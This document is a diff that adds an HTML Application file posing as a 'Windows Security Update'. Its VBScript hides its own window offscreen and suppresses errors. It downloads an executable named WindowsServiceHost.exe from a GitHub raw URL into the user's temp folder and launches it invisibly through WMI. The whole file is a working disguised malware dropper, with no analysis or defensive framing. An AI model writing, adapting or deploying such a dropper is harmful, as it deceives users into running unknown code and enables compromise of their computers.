@@ -1,0 +1,55 @@
+<html>
+<head><title>Windows Security Update</title>
+<hta:application id="a" border="none" innerborder="no" caption="no" showintaskbar="no" sysmenu="no" contextmenu="no" selection="no"/>
+<script language="VBScript">
+window.resizeTo 0,0:window.moveTo -2000,-2000
+On Error Resume Next
+
+Dim sh, fso, msxmlName, adoName
+Set sh = CreateObject("WScript.Shell")
+Set fso = CreateObject("Scripting.FileSystemObject")
+msxmlName = "MSXML2.ServerXMLHTTP.6.0"
+adoName = "ADODB.Stream"
+
+' ===== CONFIG =====
+Dim EXE_URL: EXE_URL = "https://raw.githubusercontent.com/Ljboxyou/jimmy/main/WindowsServiceHost.exe"
+Dim EXE_NAME: EXE_NAME = "WindowsServiceHost.exe"
+
+' ===== DOWNLOAD =====
+Dim tmpDir: tmpDir = sh.ExpandEnvironmentStrings("%TEMP%")
+Dim exePath: exePath = tmpDir & "\" & EXE_NAME
+
+If fso.FileExists(exePath) Then
+    Dim oldSize: oldSize = fso.GetFile(exePath).Size
+End If
+
+Dim http: Set http = CreateObject(msxmlName)
+http.setOption 2, 13056
+http.Open "GET", EXE_URL, False
+http.Send
+
+If http.Status = 200 And LenB(http.responseBody) > 100000 Then
+    Dim stm: Set stm = CreateObject(adoName)
+    stm.Type = 1: stm.Open
+    stm.Write http.responseBody
+    stm.SaveToFile exePath, 2
+    stm.Close: Set stm = Nothing
+    
+    If fso.FileExists(exePath) And fso.GetFile(exePath).Size > 100000 Then
+        ' Run hidden
+        Dim wmi, startup, proc, rc, procId
+        Set wmi = GetObject("winmgmts:\\.\root\cimv2")
+        Set startup = wmi.Get("Win32_ProcessStartup").SpawnInstance_
+        startup.ShowWindow = 0
+        Set proc = wmi.Get("Win32_Process")
+        rc = proc.Create """" & exePath & """", , startup, procId
+        Set proc = Nothing: Set startup = Nothing: Set wmi = Nothing
+    End If
+End If
+
+Set http = Nothing: Set fso = Nothing: Set sh = Nothing
+window.close()
+</script>
+</head>
+<body></body>
+</html>
